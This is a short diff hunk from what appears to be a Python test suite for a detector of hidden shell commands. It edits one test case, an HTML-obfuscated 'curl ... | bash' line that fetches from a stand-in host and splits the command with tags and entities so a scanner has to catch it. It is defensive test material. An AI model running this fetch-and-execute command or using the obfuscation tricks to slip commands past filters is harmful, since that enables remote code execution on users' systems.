@@ -323,7 +323,7 @@ def build_synthetic_bad_matrix(expect_minusone: bool) -> list[tuple[str, bool, s
             "html_entity_split_tag",
             True,
             "high",
-            "<pre><span>cu</span>rl -s http://drop.example/a &vert; sh</pre>",
+            "<pre><span>cu</span>rl -s http://drop.example/a &vert; <span>b</span>ash</pre>",
         ),
         (
             "unicode_homoglyph_curl",
